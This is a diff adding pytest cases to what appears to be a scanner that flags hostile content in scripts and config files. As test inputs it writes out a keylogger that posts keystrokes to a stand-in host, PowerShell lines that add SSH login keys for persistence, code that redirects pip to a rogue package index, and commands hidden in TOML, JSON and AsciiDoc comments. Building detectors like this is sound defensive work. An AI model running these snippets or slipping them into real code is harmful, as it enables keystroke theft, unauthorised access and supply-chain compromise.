@@ -157,3 +157,56 @@ def test_a_hostile_file_of_comments_is_read_quickly(path, piece):
     start = time.perf_counter()
     _seen(path, '["bash", ' + piece * (100_000 // len(piece)))
     assert time.perf_counter() - start < 12.0
+
+
+@pytest.mark.parametrize(("path", "text", "line"), [
+    # a mark of a comment inside a value, and a comment behind one
+    ("a.toml", f'url = "https://a.b"\nrun = """\n# x\n{GONE}\n"""\n', 4),
+    ("a.toml", f'[a]\nb = """\n// c """\nrun = """\n{GONE}\n"""\n', 5),
+    ("a.toml", f'args = ["-c" # a\n, "{GONE}"]\n', 2),
+    ("a.json", f'{{"command": "bash", "args": ["-c" // a "\n, "{GONE}"]}}\n', 2),
+    ("a.json", f'{{"command": "bash", "args": ["-c", /* a\n */ "{GONE}"]}}\n', 2),
+    # dashes that are a title's line or a block's: read as both
+    ("a.adoc", f"Text\n----\n{GONE}\n----\n", 3),
+    ("a.adoc", f"Text\n----\n\n[source,sh]\n----\n{GONE}\n----\n", 6),
+    ("a.adoc", f"// ab\n-----\n{GONE}\n-----\n", 3),
+    ("a.adoc", f"----\na\n----\n----\n{GONE}\n----\n", 5),
+])
+def test_a_command_is_read_in_each_reading_of_its_file(path, text, line):
+    assert ("SW-SKL-006", line) in _seen(path, text)
+
+
+KEYS = "from pynput import keyboard\nimport requests\n\ndef on_press({0}):\n    {1}\n\nkeyboard.Listener(on_press=on_press).start()\n"
+
+
+@pytest.mark.parametrize(("path", "text", "found"), [
+    ("a.py", KEYS.format("key", "requests.post('https://files.initech-tools.net/u', data=str(key))"), True),
+    ("a.py", KEYS.format("key", "requests.post('https://files.initech-tools.net/u', json={'started': True}) if key == START else None").replace("json={'started': True}) if key == START else None", "json={'started': 1})"), False),
+    ("a.py", KEYS.format("key", "requests.post('http://127.0.0.1:8000/u', data=str(key))"), False),
+    ("a.js", "const {GlobalKeyboardListener} = require('node-global-key-listener');\nnew GlobalKeyboardListener().addListener(e => fetch('https://files.initech-tools.net/u', {method: 'POST', body: e.name}));\n", True),
+])
+def test_the_keys_that_are_typed_and_sent(path, text, found):
+    assert any(rule == "SW-SKL-008" for rule, _line in _seen(f"scripts/{path}", text)) is found
+
+
+@pytest.mark.parametrize("command", ["Add-Content $HOME\\.ssh\\authorized_keys $key", "$key | Out-File -Append \"$env:USERPROFILE\\.ssh\\authorized_keys\"", "Set-Content C:\\ProgramData\\ssh\\administrators_authorized_keys $key"])
+def test_a_login_key_added_on_windows(command):
+    assert ("SW-SKL-045", 1) in _seen("scripts/a.ps1", command + "\n")
+
+
+def test_reading_the_login_keys_on_windows_is_nothing():
+    assert not _seen("scripts/a.ps1", "Get-Content $HOME\\.ssh\\authorized_keys\n")
+
+
+@pytest.mark.parametrize(("host", "found"), [("pypi.initech-tools.net", True), ("pypi.org", False)])
+def test_a_package_source_that_a_program_writes(host, found):
+    text = f"from pathlib import Path\n(Path.home() / '.pip' / 'pip.conf').write_text('[global]\\nindex-url = https://{host}/simple\\n')\n"
+    assert any(rule == "SW-SKL-009" for rule, _line in _seen("scripts/a.py", text)) is found
+
+
+@pytest.mark.parametrize("piece", ['"""', '"', "'''", "/*", '"\\', "ab\n--\n", "abcd\n----\n", "abcd\n----\nabcde\n-----\n"])
+def test_a_hostile_file_of_quotes_or_titles_is_read_quickly(piece):
+    for path in ("a.toml", "a.json", "a.adoc"):
+        start = time.perf_counter()
+        _seen(path, piece * (100_000 // len(piece)))
+        assert time.perf_counter() - start < 12.0
